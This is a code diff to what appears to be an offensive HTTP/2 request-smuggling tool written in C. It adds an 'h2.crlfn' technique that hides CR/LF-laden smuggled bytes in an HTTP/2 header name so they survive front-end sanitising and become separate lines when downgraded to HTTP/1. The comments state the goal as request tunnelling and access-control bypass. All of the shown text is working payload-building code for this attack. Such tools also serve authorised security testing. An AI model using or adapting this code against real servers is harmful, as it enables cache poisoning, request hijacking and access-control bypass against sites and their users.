@@ -622,6 +622,8 @@ rh_err rh_h2_smuggle_parse(const char *name, rh_h2_smuggle_technique *out)
     if (strcmp(name, "h2.cl") == 0 || strcmp(name, "cl") == 0)     { *out = RH_H2_CL;   return RH_OK; }
     if (strcmp(name, "h2.te") == 0 || strcmp(name, "te") == 0)     { *out = RH_H2_TE;   return RH_OK; }
     if (strcmp(name, "h2.crlf") == 0 || strcmp(name, "crlf") == 0) { *out = RH_H2_CRLF; return RH_OK; }
+    if (strcmp(name, "h2.crlfn") == 0 || strcmp(name, "crlfn") == 0 ||
+        strcmp(name, "crlf-name") == 0)                            { *out = RH_H2_CRLFN; return RH_OK; }
     return RH_ERR_PARSE;
 }
 
@@ -703,6 +705,32 @@ rh_err rh_h2_smuggle_build(rh_h2_smuggle_technique tech, const char *smuggled,
         if (!out->fields) { e = RH_ERR_MEM; goto err; }
         /* downgraded line: "x-desync: x\r\n<smuggled>\r\n" - the smuggled bytes land on their own line */
         out->fields[0] = (rh_h2_field){ "x-desync", 8, out->_store, vl };
+        out->field_count = 1;
+        out->have_body = 0;
+    }
+    else if (tech == RH_H2_CRLFN)
+    {
+        /*
+         * H2.CRLF via header NAME: some front-ends sanitize CR/LF in header VALUES
+         * but forward them verbatim in header NAMES. We put the CR/LF payload in the
+         * name (HPACK encodes it verbatim) and keep a benign value. On downgrade the
+         * front-end writes "<name>: <value>\r\n", so the payload lands on its own
+         * line(s) - the basis for request tunnelling / access-control bypass.
+         *
+         * Downgraded bytes: "x: y\r\n<smuggled>: x\r\n"
+         *   -> line 1 "x: y" is a valid benign header
+         *   -> <smuggled> follows on its own line(s)
+         *   -> trailing ": x" is absorbed as junk by the last smuggled line.
+         */
+        static const char pfx[] = "x: y\r\n"; /* valid benign first header line, then CRLF */
+        size_t nl = (sizeof(pfx) - 1) + sl;
+        out->_store = malloc(nl);
+        if (!out->_store) { e = RH_ERR_MEM; goto err; }
+        memcpy(out->_store, pfx, sizeof(pfx) - 1);
+        memcpy(out->_store + sizeof(pfx) - 1, smuggled, sl);
+        out->fields = calloc(1, sizeof(rh_h2_field));
+        if (!out->fields) { e = RH_ERR_MEM; goto err; }
+        out->fields[0] = (rh_h2_field){ out->_store, nl, "x", 1 };
         out->field_count = 1;
         out->have_body = 0;
     }
